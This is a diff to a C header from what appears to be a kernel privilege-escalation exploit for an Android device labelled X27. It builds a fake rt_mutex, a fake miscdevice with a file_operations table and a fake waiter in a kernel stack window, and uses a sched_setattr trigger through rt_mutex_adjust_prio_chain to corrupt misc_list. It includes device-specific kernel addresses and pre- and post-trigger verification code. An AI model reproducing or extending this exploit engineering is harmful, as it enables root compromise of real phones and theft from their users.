@@ -12,43 +12,83 @@
  *
  * Why the Y7s layout cannot be reused:
  *   Y7s  : waiter = W+0x90, fake_lock=W+0x00, F=W+0x20, T=W+0x40
- *          T overlaps waiter at T+0x50..T+0x98: fops.compat_ioctl(0x90)=waiter.parent,
- *          fops.mmap(0x98)=waiter.rb_right, open/flush/release/fsync land on zero slots.
- *   X27  : waiter = W+0x80 (0x10 earlier). With T=0x40 the overlap becomes
- *          poll(0x80), unlocked_ioctl(0x88), release(0x70<-0xB0? see below)...
- *          -> open()/close() or the ioctl HIT discriminator would hit waiter pointers.
+ *   X27  : waiter = W+0x80 (0x10 earlier) -> T must move.
  *
- * X27 layout A (this file): T starts at 0x08, sharing the table with fake_lock
- * and F; this keeps every user-reachable fops slot safe:
+ * X27 layout B (this file): T = W+0x40.  Chosen by enumerating every 8-byte
+ * aligned T against the *post-trigger* window state produced by
+ * rt_mutex_adjust_pi -> rt_mutex_adjust_prio_chain -> rb_erase_cached (X27
+ * vmlinux.elf, see g3_apply_trigger_model() below):
  *
- *   abs  fops slot         source field                value
- *   0x08 owner             fake_lock.waiters.rb_root    0
- *   0x10 llseek            fake_lock.rb_leftmost        waiter  (POISON: never lseek)
- *   0x18 read              fake_lock.owner              0       -> read() = -EINVAL
- *   0x20 write             F.minor + hi                minor   (POISON: never write)
- *   0x28 read_iter         F.name                      0
- *   0x30 write_iter        F.fops                      T       (POISON: never write)
- *   0x38 iterate           F.list.next                 pc=A-8  (POISON: never getdents)
- *   0x40 iterate_shared    F.list.prev                 0
- *   0x48 poll              0                           0
- *   0x50 unlocked_ioctl    0                           0       -> ioctl() = -ENOTTY (HIT)
- *   0x58 compat_ioctl      0                           0
- *   0x60 mmap              0                           0       (safe by accident)
- *   0x68 open              0                           0
- *   0x70 flush             0                           0
- *   0x78 release           0                           0
- *   0x80 fsync             waiter.tree.parent_color    pc      (POISON: never fsync)
- *   0x88 fasync            waiter.tree.rb_right        R=W+0x38 (only if FASYNC flag)
- *   0x90 lock              waiter.tree.rb_left        0
- *   0x98 sendpage          waiter.pi_tree.parent      0
- *   0xA0 get_unmapped_area waiter.pi_tree.rb_right    0
- *   0xA8 check_flags       waiter.pi_tree.rb_left     0
- *   (T spans [0x08, 0xB0) — waiter.lock @0xB8 / prio @0xC0 are OUTSIDE the fops table)
+ *   post-trigger writes into the window:
+ *     *(A) = R           misc_list.next = &F.list (A = &misc_list, R = W+0x38)
+ *     *(R) = A-8         F.list.next = A-8  (pc)
+ *     *(W+0x08) = waiter fake_lock.waiters.rb_root.rb_node := waiter
+ *     *(W+0x10) = waiter fake_lock.waiters.rb_leftmost := waiter
+ *     *(W+0x80) = 1      waiter.tree.parent_color := RB_BLACK (insert root)
+ *     *(W+0x88) = 0      waiter.tree.rb_right := 0
+ *     *(W+0x90) = 0      waiter.tree.rb_left := 0
+ *     *(W+0xC0) = 120    waiter.prio := task->prio (SCHED_NORMAL)
+ *     *(W+0xC8) = 0      waiter.deadline := task->dl.deadline
+ *
+ *   fops table at T = W+0x40 (all values are post-trigger):
+ *     abs  fops slot          W abs      value                note
+ *     0x40 owner              0x40       0                    post-trigger
+ *     0x48 llseek             0x48       0
+ *     0x50 read               0x50       0                    read()  -> -EINVAL
+ *     0x58 write              0x58       0                    write() -> -EINVAL
+ *     0x60 read_iter          0x60       0
+ *     0x68 write_iter         0x68       0
+ *     0x70 iterate            0x70       0
+ *     0x78 iterate_shared     0x78       0
+ *     0x80 poll               0x80       1 (waiter.pc=1)      POISON: never poll/select/epoll
+ *     0x88 unlocked_ioctl     0x88       0 (was R pre)        ioctl() -> -ENOTTY (HIT)
+ *     0x90 compat_ioctl       0x90       0
+ *     0x98 mmap               0x98       0                    mmap()  -> -ENODEV
+ *     0xA0 open               0xA0       0
+ *     0xA8 flush              0xA8       0
+ *     0xB0 release            0xB0       0
+ *     0xB8 fsync              0xB8       fake_lock (waiter.lock)   POISON: never fsync
+ *     0xC0 fasync             0xC0       120 (waiter.prio)         POISON: only if O_ASYNC
+ *     0xC8 lock               0xC8       0
+ *     0xD0 sendpage           0xD0       0
+ *     0xD8 get_unmapped_area  0xD8       0
+ *     0xE0 check_flags        0xE0       0
+ *     (T spans [0x40, 0xE8) — inside the 0x108 window)
+ *
+ *   Why not layout A (T=W+0x08)?  The chain writes *(W+0x08)=waiter while
+ *   re-queuing the waiter, so layout A's fops.owner becomes the waiter pointer
+ *   and misc_open() calls try_module_get(waiter) which reads/writes
+ *   waiter+0x318 (module->refcnt) = W+0x398, past the top of the 16 KiB stack.
+ *   Layout B keeps owner at W+0x40 = 0 so try_module_get(NULL) returns true.
+ *   Layout B also keeps read/read_iter/mmap/open/flush/release zero.
+ *
+ * Pre-trigger constraints read by the chain (rt_mutex_adjust_prio_chain):
+ *   fake_lock (struct rt_mutex) at W+0x00:
+ *     +0x00 wait_lock        0          raw_spin_trylock succeeds
+ *     +0x08 waiters.rb_root  0          (post := waiter)
+ *     +0x10 waiters.leftmost waiter     top_waiter == waiter check
+ *     +0x18 owner            0          != task, so the chain erases/re-queues
+ *   F (struct miscdevice) at W+0x20:
+ *     +0x00 minor            target minor (57 = /dev/ashmem, 10:57)
+ *     +0x08 name             0
+ *     +0x10 fops             T (= W+0x40)
+ *     +0x18 list.next        pc = A-8  (also R = W+0x38 = &F.list)
+ *   waiter (struct rt_mutex_waiter) at W+0x80:
+ *     +0x00 tree.parent_color pc = A-8  (rb_parent after &~3; parent->rb_left
+ *                                        read at A+8, store to parent->rb_right
+ *                                        at A-8+8 = A  => *(misc_list) = R)
+ *     +0x08 tree.rb_right     R = W+0x38
+ *     +0x10 tree.rb_left      0
+ *     +0x18..0x30 pi_tree/task 0
+ *     +0x38 lock              fake_lock (must equal the lock arg)
+ *     +0x40 prio              130 (!= task->prio 120 => chain does not bail)
+ *     +0x48 deadline          0   (only compared when prio equal)
  *
  * IPv4 family checks (do_ip_setsockopt, after the copy):
- *   ldrh [sp+0x28] == AF_INET(2)?  sp+0x20=W -> W+0x08 low16 == 0   -> mismatch, -EADDRNOTAVAIL
- *   ldrh [sp+0xA8] == AF_INET(2)?  -> W+0x88 low16 == low16(R)     -> mismatch (0x3CE8 on a 16K-aligned stack)
- * Both fail -> the syscall returns -EADDRNOTAVAIL right after the copy, never walking mc lists.
+ *   ldrh [sp+0x28] == AF_INET(2)?  sp+0x20=W -> buf+0x08 low16
+ *   ldrh [sp+0xA8] == AF_INET(2)?  -> buf+0x88 low16
+ *   pre-trigger: buf+0x08 = 0 (lo16 0), buf+0x88 = R (lo16 0x3CE8+base) -> both
+ *   mismatch -> -EADDRNOTAVAIL right after the copy, never walking mc lists.
  */
 #ifndef G3_LAYOUT_X27_H
 #define G3_LAYOUT_X27_H
@@ -66,16 +106,24 @@
 #define G3_FAKELOCK_OFF     0x00u
 #define G3_FAKELOCK_END     0x20u
 #define G3_F_OFF            0x20u
-#define G3_R_OFF            0x38u   /* F + 0x18 */
-#define G3_T_OFF            0x08u   /* X27: shared with fake_lock/F */
-#define G3_T_SPAN           0xA8u
+#define G3_R_OFF            0x38u   /* F + 0x18 = &F.list */
+#define G3_T_OFF            0x40u   /* layout B: post-trigger-safe fops table */
+#define G3_T_SPAN           0xA8u   /* through check_flags */
 #define G3_WAITER_OFF       0x80u
 #define G3_WAITER_END       0xD0u
+#define G3_WAITER_TREE_PC   0x80u
+#define G3_WAITER_TREE_R    0x88u
+#define G3_WAITER_TREE_L    0x90u
+#define G3_WAITER_TASK      0xB0u
+#define G3_WAITER_LOCK      0xB8u
+#define G3_WAITER_PRIO      0xC0u
+#define G3_WAITER_DEADLINE  0xC8u
 #define G3_SCRATCH_MAGIC_OFF 0xE8u
 #define G3_SCRATCH_SELF_OFF  0xF0u
 
-/* miscdevice / fops field offsets (device-verified in target_x27.h) */
+/* miscdevice / fops field offsets (X27-verified in device-x27.md §1.2) */
 #define G3_MISCDEV_MINOR    0x00u
+#define G3_MISCDEV_NAME     0x08u
 #define G3_MISCDEV_FOPS     0x10u
 #define G3_MISCDEV_LIST     0x18u
 #define G3_FOPS_OWNER       0x00u
@@ -100,6 +148,10 @@
 #define G3_FOPS_GET_UNMAPPED 0x98u
 #define G3_FOPS_CHECK_FLAGS 0xA0u
 
+/* task->prio after sched_setattr(tid, SCHED_NORMAL) — the chain compares
+ * waiter.prio (130) with it and must see a mismatch to re-queue/erase. */
+#define G3_TRIG_TASK_PRIO   120u
+
 typedef enum {
     G3K_ZERO = 0, G3K_FAKELOCK, G3K_WAITER, G3K_F, G3K_T, G3K_R, G3K_PC,
     G3K_PRIO, G3K_MINOR, G3K_MINOR_HI, G3K_MAGIC, G3K_SELF
@@ -114,41 +166,41 @@ struct g3_slot {
 };
 
 static const struct g3_slot g3_slots[] = {
-    { 0x00, 8, G3K_ZERO,      "fake_lock.wait_lock",        "" },
-    { 0x08, 8, G3K_ZERO,      "fake_lock.waiters.rb_root / fops.owner / family1", "lo16=0 != AF_INET" },
-    { 0x10, 8, G3K_WAITER,    "fake_lock.rb_leftmost / fops.llseek", "POISON: never lseek" },
-    { 0x18, 8, G3K_ZERO,      "fake_lock.owner / fops.read", "read() -> -EINVAL" },
-    { 0x20, 4, G3K_MINOR,     "F.minor / fops.write(lo)",    "POISON: never write" },
-    { 0x24, 4, G3K_MINOR_HI,  "F.minor hi",                  "" },
-    { 0x28, 8, G3K_ZERO,      "F.name / fops.read_iter",     "" },
-    { 0x30, 8, G3K_T,         "F.fops / fops.write_iter",    "POISON: never write" },
-    { 0x38, 8, G3K_PC,        "F.list.next / fops.iterate",  "POISON: never getdents" },
-    { 0x40, 8, G3K_ZERO,      "F.list.prev / fops.iterate_shared", "" },
-    { 0x48, 8, G3K_ZERO,      "fops.poll",                   "" },
-    { 0x50, 8, G3K_ZERO,      "fops.unlocked_ioctl",         "ioctl() -> -ENOTTY: HIT discriminator" },
-    { 0x58, 8, G3K_ZERO,      "fops.compat_ioctl",           "" },
-    { 0x60, 8, G3K_ZERO,      "fops.mmap",                   "safe: 0" },
-    { 0x68, 8, G3K_ZERO,      "fops.open",                   "" },
-    { 0x70, 8, G3K_ZERO,      "fops.flush",                  "" },
-    { 0x78, 8, G3K_ZERO,      "fops.release",                "" },
-    { 0x80, 8, G3K_PC,        "waiter.tree.parent_color / fops.fsync", "== A-8; POISON: never fsync" },
-    { 0x88, 8, G3K_R,         "waiter.tree.rb_right / fops.fasync / family2", "lo16 != AF_INET; only if FASYNC" },
-    { 0x90, 8, G3K_ZERO,      "waiter.tree.rb_left / fops.lock", "" },
-    { 0x98, 8, G3K_ZERO,      "waiter.pi_tree.parent_color / fops.sendpage", "" },
-    { 0xA0, 8, G3K_ZERO,      "waiter.pi_tree.rb_right / fops.get_unmapped_area", "" },
-    { 0xA8, 8, G3K_ZERO,      "waiter.pi_tree.rb_left / fops.check_flags", "" },
-    { 0xB0, 8, G3K_ZERO,      "waiter.task",                 "" },
-    { 0xB8, 8, G3K_FAKELOCK,  "waiter.lock",                 "top_waiter BUG_ON(w->lock != lock)" },
-    { 0xC0, 4, G3K_PRIO,      "waiter.prio",                 "130 != 120 => chain erases" },
-    { 0xC4, 4, G3K_ZERO,      "(prio pad)",                  "" },
-    { 0xC8, 8, G3K_ZERO,      "waiter.deadline/pad",         "" },
-    { 0xD0, 8, G3K_ZERO,      "(tail)",                      "" },
-    { 0xD8, 8, G3K_ZERO,      "(tail)",                      "" },
-    { 0xE0, 8, G3K_ZERO,      "(tail)",                      "" },
-    { 0xE8, 8, G3K_MAGIC,     "scratch.magic",               "forensic" },
-    { 0xF0, 8, G3K_SELF,      "scratch.self",                "forensic" },
-    { 0xF8, 8, G3K_ZERO,      "(tail)",                      "" },
-    { 0x100, 8, G3K_ZERO,     "(tail)",                      "" },
+    { 0x00, 8, G3K_ZERO,      "fake_lock.wait_lock",          "raw_spin_trylock ok" },
+    { 0x08, 8, G3K_ZERO,      "fake_lock.waiters.rb_root / family1", "lo16=0 != AF_INET; post := waiter" },
+    { 0x10, 8, G3K_WAITER,    "fake_lock.waiters.leftmost",   "top_waiter must be waiter" },
+    { 0x18, 8, G3K_ZERO,      "fake_lock.owner",              "0 != task -> chain proceeds" },
+    { 0x20, 4, G3K_MINOR,     "F.minor",                      "matches inode i_rdev minor" },
+    { 0x24, 4, G3K_MINOR_HI,  "F.minor hi",                   "" },
+    { 0x28, 8, G3K_ZERO,      "F.name",                       "" },
+    { 0x30, 8, G3K_T,         "F.fops",                       "= T = W+0x40" },
+    { 0x38, 8, G3K_PC,        "F.list.next (R)",              "pc = A-8; post *(R)=A-8" },
+    { 0x40, 8, G3K_ZERO,      "F.list.prev / fops.owner",     "owner=0 -> try_module_get(NULL)" },
+    { 0x48, 8, G3K_ZERO,      "fops.llseek",                  "" },
+    { 0x50, 8, G3K_ZERO,      "fops.read",                    "read() -> -EINVAL" },
+    { 0x58, 8, G3K_ZERO,      "fops.write",                   "write() -> -EINVAL" },
+    { 0x60, 8, G3K_ZERO,      "fops.read_iter",               "" },
+    { 0x68, 8, G3K_ZERO,      "fops.write_iter",              "" },
+    { 0x70, 8, G3K_ZERO,      "fops.iterate",                 "" },
+    { 0x78, 8, G3K_ZERO,      "fops.iterate_shared",          "" },
+    { 0x80, 8, G3K_PC,        "waiter.tree.parent_color / fops.poll", "pre=pc post=1; POISON: never poll" },
+    { 0x88, 8, G3K_R,         "waiter.tree.rb_right / fops.unlocked_ioctl / family2", "pre=R post=0; ioctl -> -ENOTTY (HIT)" },
+    { 0x90, 8, G3K_ZERO,      "waiter.tree.rb_left / fops.compat_ioctl", "" },
+    { 0x98, 8, G3K_ZERO,      "waiter.pi_tree.parent_color / fops.mmap", "mmap() -> -ENODEV" },
+    { 0xA0, 8, G3K_ZERO,      "waiter.pi_tree.rb_right / fops.open", "" },
+    { 0xA8, 8, G3K_ZERO,      "waiter.pi_tree.rb_left / fops.flush", "" },
+    { 0xB0, 8, G3K_ZERO,      "waiter.task / fops.release",   "" },
+    { 0xB8, 8, G3K_FAKELOCK,  "waiter.lock / fops.fsync",     "must == lock; POISON: never fsync" },
+    { 0xC0, 4, G3K_PRIO,      "waiter.prio / fops.fasync",    "130 != 120; post=120; POISON fasync" },
+    { 0xC4, 4, G3K_ZERO,      "fops.lock lo / prio pad",      "" },
+    { 0xC8, 8, G3K_ZERO,      "waiter.deadline / fops.lock",  "" },
+    { 0xD0, 8, G3K_ZERO,      "fops.sendpage",                "" },
+    { 0xD8, 8, G3K_ZERO,      "fops.get_unmapped_area",       "" },
+    { 0xE0, 8, G3K_ZERO,      "fops.check_flags",             "" },
+    { 0xE8, 8, G3K_MAGIC,     "scratch.magic (past fops table)", "forensic" },
+    { 0xF0, 8, G3K_SELF,      "scratch.self",                 "forensic" },
+    { 0xF8, 8, G3K_ZERO,      "(tail)",                       "" },
+    { 0x100, 8, G3K_ZERO,     "(tail)",                       "" },
 };
 #define G3_NSLOTS ((int)(sizeof(g3_slots) / sizeof(g3_slots[0])))
 
@@ -216,6 +268,16 @@ static inline uint32_t g3_ld32(const unsigned char *p)
     for (b = 0; b < 4; b++) v |= (uint32_t)p[b] << (8 * b);
     return v;
 }
+static inline void g3_put64(unsigned char *p, uint64_t v)
+{
+    unsigned b;
+    for (b = 0; b < 8; b++) p[b] = (unsigned char)(v >> (8 * b));
+}
+static inline void g3_put32(unsigned char *p, uint32_t v)
+{
+    unsigned b;
+    for (b = 0; b < 4; b++) p[b] = (unsigned char)(v >> (8 * b));
+}
 
 /* ---- S1 canary payload (no kernel pointers, reject-by-construction) ----
  * Pattern qword i = 0xAAAA000000000000 | i, then the two family slots
@@ -250,6 +312,26 @@ static inline const char *g3_reach(const unsigned char *buf, int fop_off)
     return g3_ld64(buf + G3_T_OFF + fop_off) ? "nonzero" : "zero";
 }
 
+/* ---- post-trigger model ------------------------------------------------
+ * Applies the X27-verified writes of the sched_setattr trigger
+ * (rt_mutex_adjust_pi -> rt_mutex_adjust_prio_chain -> rb_erase_cached ->
+ * rb_insert_color_cached) to a copy of the window.  Evidence:
+ *   rt_mutex_adjust_pi         0xffffff800817e270
+ *   rt_mutex_adjust_prio_chain 0xffffff800817e320 (erase call at +0x308,
+ *                              re-insert at +0x3d0, rb_insert at +0x3d0)
+ *   rb_erase_cached            0xffffff8009307a68
+ * The misc_list writes (*(A)=R, *(R)=A-8) are outside this buffer. */
+static inline void g3_apply_trigger_model(const struct g3_geo *g, unsigned char *buf)
+{
+    g3_put64(buf + 0x08, g->waiter);        /* fake_lock.waiters.rb_root */
+    g3_put64(buf + 0x10, g->waiter);        /* fake_lock.waiters.leftmost */
+    g3_put64(buf + 0x80, 1);                /* waiter.tree.parent_color = RB_BLACK */
+    g3_put64(buf + 0x88, 0);                /* waiter.tree.rb_right */
+    g3_put64(buf + 0x90, 0);                /* waiter.tree.rb_left */
+    g3_put32(buf + 0xC0, G3_TRIG_TASK_PRIO);/* waiter.prio := task->prio */
+    g3_put64(buf + 0xC8, 0);                /* waiter.deadline := 0 (normal task) */
+}
+
 static inline int g3_verify(const struct g3_geo *g, const unsigned char *buf, const char **why)
 {
     int i;
@@ -258,11 +340,10 @@ static inline int g3_verify(const struct g3_geo *g, const unsigned char *buf, co
     if (g->E - g->W != G3_W_DEPTH) { *why = "E - W != 0x210"; return -1; }
     if (g->waiter != g->W + G3_WAITER_OFF) { *why = "waiter != W + 0x80"; return -1; }
     if (g->R != g->F + G3_MISCDEV_LIST) { *why = "R != F + 0x18"; return -1; }
-    if (g->T != g->W + G3_T_OFF) { *why = "T != W + 0x08"; return -1; }
+    if (g->T != g->W + G3_T_OFF) { *why = "T != W + 0x40"; return -1; }
     if (g->T + G3_T_SPAN > g->W + G3_W_SIZE) { *why = "fops table leaves the window"; return -1; }
-    if (g->waiter + G3_WAITER_END - G3_WAITER_OFF > g->W + G3_W_SIZE) { *why = "waiter leaves the window"; return -1; }
-    if (g->F < g->W + G3_FAKELOCK_END || g->F + 0x20 > g->waiter) { *why = "F outside [0x20,0x60]"; return -1; }
-    if (g->T + G3_FOPS_RELEASE + 8 > g->W + G3_W_SIZE) { *why = "release slot outside window"; return -1; }
+    if (g->waiter + (G3_WAITER_END - G3_WAITER_OFF) > g->W + G3_W_SIZE) { *why = "waiter leaves the window"; return -1; }
+    if (g->F < g->W + G3_FAKELOCK_END || g->F + 0x20 > g->waiter) { *why = "F outside [0x20,0x80)"; return -1; }
 
     for (i = 0; i < G3_NSLOTS; i++) {
         const struct g3_slot *s = &g3_slots[i];
@@ -277,37 +358,66 @@ static inline int g3_verify(const struct g3_geo *g, const unsigned char *buf, co
             for (b = 0; b < s->width; b++) v |= (uint64_t)buf[s->off + b] << (8 * b);
             if (v != g3_slot_value(g, s)) { *why = "buffer != table"; return -1; }
         }
-        /* IPv4 do_ip_setsockopt family checks: must NOT equal AF_INET(2) -> -EADDRNOTAVAIL */
-        if ((g3_ld32(buf + 0x08) & 0xFFFF) == 2) { *why = "W+0x08 lo16 == AF_INET"; return -1; }
-        if ((g3_ld32(buf + 0x88) & 0xFFFF) == 2) { *why = "W+0x88 lo16 == AF_INET"; return -1; }
-        /* fake lock */
+        /* IPv4 family checks (pre-trigger): must NOT equal AF_INET(2) */
+        if ((g3_ld32(buf + 0x08) & 0xFFFFu) == 2u) { *why = "W+0x08 lo16 == AF_INET"; return -1; }
+        if ((g3_ld32(buf + 0x88) & 0xFFFFu) == 2u) { *why = "W+0x88 lo16 == AF_INET"; return -1; }
+        /* fake_lock (struct rt_mutex) */
         if (g3_ld64(buf + 0x00) != 0) { *why = "wait_lock != 0"; return -1; }
         if (g3_ld64(buf + 0x08) != 0) { *why = "waiters.rb_root != 0"; return -1; }
         if (g3_ld64(buf + 0x10) != g->waiter) { *why = "rb_leftmost != waiter"; return -1; }
         if (g3_ld64(buf + 0x18) != 0) { *why = "fake_lock.owner != 0"; return -1; }
         /* miscdevice F */
         if (g3_ld32(buf + 0x20) != g->minor) { *why = "F.minor mismatch"; return -1; }
+        if (g3_ld64(buf + 0x28) != 0) { *why = "F.name != 0"; return -1; }
         if (g3_ld64(buf + 0x30) != g->T) { *why = "F.fops != T"; return -1; }
-        /* waiter domain: only documented non-zero fields */
-        if (g3_ld64(buf + 0x80) != g->pc) { *why = "W+0x80 != pc"; return -1; }
-        if (g3_ld64(buf + 0x88) != g->R) { *why = "W+0x88 != R"; return -1; }
-        if (g3_ld64(buf + 0x90) != 0) { *why = "W+0x90 != 0"; return -1; }
+        if (g3_ld64(buf + 0x38) != g->pc) { *why = "F.list.next != pc"; return -1; }
+        /* waiter domain (pre-trigger): only documented non-zero fields */
+        if (g3_ld64(buf + 0x80) != g->pc) { *why = "waiter.tree.parent_color != pc"; return -1; }
+        if (g3_ld64(buf + 0x88) != g->R) { *why = "waiter.tree.rb_right != R"; return -1; }
+        if (g3_ld64(buf + 0x90) != 0) { *why = "waiter.tree.rb_left != 0"; return -1; }
         if (g3_ld64(buf + 0x98) != 0 || g3_ld64(buf + 0xA0) != 0 || g3_ld64(buf + 0xA8) != 0) { *why = "pi_tree != 0"; return -1; }
         if (g3_ld64(buf + 0xB0) != 0) { *why = "waiter.task != 0"; return -1; }
         if (g3_ld64(buf + 0xB8) != g->fake_lock) { *why = "waiter.lock != fake_lock"; return -1; }
         if (g3_ld32(buf + 0xC0) != (uint32_t)G3_STAMP_PRIO) { *why = "waiter.prio != 130"; return -1; }
-        /* user-reachable fops slots: open/flush/release/owner/mmap/poll must be zero */
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_OWNER) != 0) { *why = "fops.owner != 0"; return -1; }
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_OPEN) != 0) { *why = "fops.open != 0"; return -1; }
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_FLUSH) != 0) { *why = "fops.flush != 0"; return -1; }
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_RELEASE) != 0) { *why = "fops.release != 0"; return -1; }
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_MMAP) != 0) { *why = "fops.mmap != 0"; return -1; }
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_POLL) != 0) { *why = "fops.poll != 0"; return -1; }
-        /* read() must end in -EINVAL: read==0 and read_iter==0 */
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_READ) != 0) { *why = "fops.read != 0"; return -1; }
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_READ_ITER) != 0) { *why = "fops.read_iter != 0"; return -1; }
-        /* HIT discriminator: ioctl must end in -ENOTTY */
-        if (g3_ld64(buf + G3_T_OFF + G3_FOPS_UNLOCKED_IOCTL) != 0) { *why = "fops.unlocked_ioctl != 0"; return -1; }
+        if (g3_ld64(buf + 0xC8) != 0) { *why = "waiter.deadline != 0"; return -1; }
+    }
+    return 0;
+}
+
+/* post-trigger invariants: fops slots reachable from VFS must be 0 (or a
+ * documented poison slot that must never be invoked). */
+static inline int g3_verify_post(const struct g3_geo *g, const unsigned char *pre, const char **why)
+{
+    unsigned char b[G3_W_SIZE];
+    unsigned i;
+    static const struct { uint16_t fop; const char *nm; } zero_need[] = {
+        { G3_FOPS_OWNER, "owner" }, { G3_FOPS_LLSEEK, "llseek" },
+        { G3_FOPS_READ, "read" }, { G3_FOPS_WRITE, "write" },
+        { G3_FOPS_READ_ITER, "read_iter" }, { G3_FOPS_WRITE_ITER, "write_iter" },
+        { G3_FOPS_ITERATE, "iterate" }, { G3_FOPS_ITERATE_SH, "iterate_shared" },
+        { G3_FOPS_UNLOCKED_IOCTL, "unlocked_ioctl" }, { G3_FOPS_COMPAT_IOCTL, "compat_ioctl" },
+        { G3_FOPS_MMAP, "mmap" }, { G3_FOPS_OPEN, "open" },
+        { G3_FOPS_FLUSH, "flush" }, { G3_FOPS_RELEASE, "release" },
+        { G3_FOPS_LOCK, "lock" }, { G3_FOPS_SENDPAGE, "sendpage" },
+        { G3_FOPS_GET_UNMAPPED, "get_unmapped_area" }, { G3_FOPS_CHECK_FLAGS, "check_flags" },
+    };
+    static const struct { uint16_t fop; const char *nm; } poison[] = {
+        { G3_FOPS_POLL, "poll" }, { G3_FOPS_FSYNC, "fsync" }, { G3_FOPS_FASYNC, "fasync" },
+    };
+    for (i = 0; i < G3_W_SIZE; i++) b[i] = pre[i];
+    g3_apply_trigger_model(g, b);
+
+    if (g3_ld64(b + 0x08) != g->waiter) { *why = "post: fake_lock.rb_root != waiter"; return -1; }
+    if (g3_ld64(b + 0x10) != g->waiter) { *why = "post: rb_leftmost != waiter"; return -1; }
+    if (g3_ld64(b + 0x80) != 1) { *why = "post: waiter.parent_color != 1"; return -1; }
+    if (g3_ld64(b + 0x88) != 0 || g3_ld64(b + 0x90) != 0) { *why = "post: waiter.tree != {0,0}"; return -1; }
+    if (g3_ld32(b + 0xC0) != (uint32_t)G3_TRIG_TASK_PRIO) { *why = "post: waiter.prio != 120"; return -1; }
+
+    for (i = 0; i < sizeof(zero_need) / sizeof(zero_need[0]); i++) {
+        if (g3_ld64(b + G3_T_OFF + zero_need[i].fop) != 0) { *why = zero_need[i].nm; return -1; }
+    }
+    for (i = 0; i < sizeof(poison) / sizeof(poison[0]); i++) {
+        if (g3_ld64(b + G3_T_OFF + poison[i].fop) == 0) { *why = poison[i].nm; return -1; }
     }
     return 0;
 }
